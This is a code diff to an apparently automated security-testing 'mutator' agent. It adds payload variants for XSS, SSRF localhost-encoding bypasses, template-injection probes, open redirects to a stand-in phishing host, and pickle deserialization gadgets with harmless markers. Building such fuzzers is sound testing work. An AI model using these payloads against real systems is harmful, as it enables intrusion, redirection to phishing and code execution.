@@ -1,6 +1,7 @@
 from __future__ import annotations
 
 import re
+from urllib.parse import urlparse
 
 from llm_client import LLMClient
 
@@ -46,7 +47,11 @@ class MutatorAgent:
             "Command Injection": "implemented",
             "Path Traversal": "implemented",
             "Hardcoded Secret": "not applicable",
-            "Cross-Site Scripting": "framework-ready, mutation strategy pending",
+            "Cross-Site Scripting": "implemented",
+            "SSRF": "implemented",
+            "Server-Side Template Injection": "implemented",
+            "Open Redirect": "implemented",
+            "Insecure Deserialization": "implemented",
         }
 
     def _llm_mutations(self, vulnerability_type: str, winning_payload: str, count: int) -> list[str]:
@@ -117,6 +122,63 @@ class MutatorAgent:
 
     def _mutate_hardcoded_secret(self, payload: str) -> list[str]:
         return []
+
+    def _mutate_cross_site_scripting(self, payload: str) -> list[str]:
+        variants = [
+            "<img src=x onerror=alert('YATA_XSS')>",
+            "<svg onload=alert('YATA_XSS')>",
+            "\"><script>alert('YATA_XSS')</script>",
+            "<ScRiPt>alert('YATA_XSS')</ScRiPt>",
+        ]
+        return [variant for variant in variants if variant != payload]
+
+    def _mutate_ssrf(self, payload: str) -> list[str]:
+        parsed = urlparse(payload)
+        rest = parsed.path or "/"
+        variants = [
+            f"http://127.1{rest}",
+            f"http://0177.0.0.1{rest}",
+            f"http://2130706433{rest}",
+            f"http://localhost{rest}",
+            f"https://127.0.0.1{rest}",
+        ]
+        return [variant for variant in variants if variant != payload]
+
+    def _mutate_server_side_template_injection(self, payload: str) -> list[str]:
+        variants = ["{{6*8}}", "{{9*9}}", "{{11*11}}", "{{12*12}}"]
+        return [variant for variant in variants if variant != payload]
+
+    def _mutate_open_redirect(self, payload: str) -> list[str]:
+        variants = [
+            "//evil-yata-test.example/phish",
+            "https://evil-yata-test.example/phish",
+            "/\\evil-yata-test.example/phish",
+            "https:evil-yata-test.example/phish",
+        ]
+        return [variant for variant in variants if variant != payload]
+
+    def _mutate_insecure_deserialization(self, payload: str) -> list[str]:
+        import base64
+        import pickle
+
+        class _MarkerA:
+            def __reduce__(self):
+                return (str, ("YATA_PICKLE_RCE_ALT_A",))
+
+        class _MarkerB:
+            def __reduce__(self):
+                return (repr, ("YATA_PICKLE_RCE_ALT_B",))
+
+        class _MarkerC:
+            def __reduce__(self):
+                return (str, ("YATA_PICKLE_RCE_ALT_C",))
+
+        variants = [
+            base64.b64encode(pickle.dumps(_MarkerA(), protocol=0)).decode("ascii"),
+            base64.b64encode(pickle.dumps(_MarkerB(), protocol=2)).decode("ascii"),
+            base64.b64encode(pickle.dumps(_MarkerC())).decode("ascii"),
+        ]
+        return [variant for variant in variants if variant != payload]
 
 
 def _toggle_case_keyword(payload: str, keyword: str) -> str:
